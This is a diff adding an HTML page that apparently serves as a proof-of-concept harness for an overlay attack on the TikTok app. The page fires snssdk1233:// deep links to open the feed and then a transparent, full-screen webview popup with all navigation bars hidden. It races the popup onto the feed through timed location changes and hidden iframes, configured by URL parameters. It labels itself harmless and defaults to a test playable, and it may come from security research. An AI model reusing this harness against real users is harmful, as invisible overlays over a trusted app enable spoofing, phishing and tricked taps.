@@ -1,0 +1,39 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>stage</title></head>
+<body style="margin:0;background:#131;color:#9f9;font:13px monospace;padding:60px 12px 12px;word-break:break-all">
+<b>stage: configurable stage page for the overlay chain (harmless)</b><pre id="o"></pre>
+<script>
+// Settings come from the link, so one page covers every variant:
+//   overlay = page to show in the overlay (default: TikTok-hosted test playable v8)
+//   order   = burst (feed, then overlay at 5/15/30/60 ms) | feed-first | overlay-first | overlay-only
+//   delay   = ms between the two steps (feed-first / overlay-first), default 100
+//   via     = location | iframe: how links are fired, default location
+//   wait    = ms before starting, default 1000
+//   v       = anything; changes the URL so caches can't serve an old copy
+var q = new URLSearchParams(location.search);
+var OVERLAY = q.get('overlay') || 'https://sf-tk-sg.ibytedtos.com/obj/union-fe-sg/playable/caeb36413f35f315aa1bef9fef2d5621/index.html';
+var ORDER = q.get('order') || 'burst', DELAY = +(q.get('delay') || 100), VIA = q.get('via') || 'location', WAIT = +(q.get('wait') || 1000);
+var H = '&use_spark=1&trans_status_bar=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&hide_nav_bar=1&hide_more=1&should_full_screen=1&hide_status_bar=1&hide_title_bar=1&width=100%25&height=100%25&radius=0';
+var POP = 'snssdk1233://webview_popup?url=' + encodeURIComponent(OVERLAY) + H, FEED = 'snssdk1233://feed';
+var o = document.getElementById('o');
+function log(m) { o.textContent += new Date().toISOString().slice(11, 23) + ' ' + m + '\n'; }
+function frame(u) { var f = document.createElement('iframe'); f.style.display = 'none'; f.src = u; document.body.appendChild(f); }
+function fire(name, u, via) { log('fire ' + name + ' via ' + (via || VIA)); if ((via || VIA) === 'iframe') frame(u); else location.href = u; }
+log('loaded ' + location.href);
+log('order=' + ORDER + ' delay=' + DELAY + ' via=' + VIA + ' wait=' + WAIT);
+log('overlay=' + OVERLAY);
+setTimeout(function () {
+  if (ORDER === 'burst') {
+    fire('feed', FEED, 'location');
+    setTimeout(function () { fire('overlay', POP, 'iframe'); }, 5);
+    setTimeout(function () { fire('overlay', POP, 'location'); }, 15);
+    setTimeout(function () { fire('overlay', POP, 'iframe'); }, 30);
+    setTimeout(function () { fire('overlay', POP, 'location'); }, 60);
+  } else if (ORDER === 'feed-first') {
+    fire('feed', FEED); setTimeout(function () { fire('overlay', POP); }, DELAY);
+  } else if (ORDER === 'overlay-first') {
+    fire('overlay', POP); setTimeout(function () { fire('feed', FEED); }, DELAY);
+  } else {
+    fire('overlay', POP);
+  }
+}, WAIT);
+</script></body></html>
